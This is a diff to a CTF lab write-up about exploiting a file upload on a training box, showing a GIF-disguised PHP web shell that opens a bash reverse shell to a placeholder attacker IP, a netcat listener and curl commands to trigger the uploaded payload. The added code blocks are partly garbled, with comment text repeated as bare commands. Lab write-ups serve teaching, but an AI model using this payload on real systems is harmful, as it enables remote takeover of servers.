@@ -321,13 +321,21 @@ GIF89a<?php shell_exec("/bin/bash -c 'bash -i >& /dev/tcp/<YOUR_IP>/443 0>&1'");
 
 ### 3. Verifying & Triggering the Reverse Shell
 Navigating to the upload directory (`/assets/data/usrimg/`) confirmed that the modified file (`she_ll.jpg.phtml`) was present on the server. Clicking on the uploaded file executed the payload and triggered a reverse shell connection on the listener.
+
+```bash
+# Trigger the uploaded payload via browser or curl
+Trigger the uploaded payload via browser curl
+curl -k https://robyns-petshop.thm/assets/data/usrimg/
+```
+```bash
+Trigger the uploaded payload via browser
+https://robyns-petshop.thm/assets/data/usrimg/
+```
 ```bash
 # Start Netcat listener on local machine
 nc -lvnp 443
-
-# Trigger the uploaded payload via browser or curl
-curl -k https://robyns-petshop.thm
 ```
+
 
 ## 📸 Proof of Concept (PoC):
 ![Directory Listing and Reverse Shell Trigger](./PoC/Screenshot_27.png)
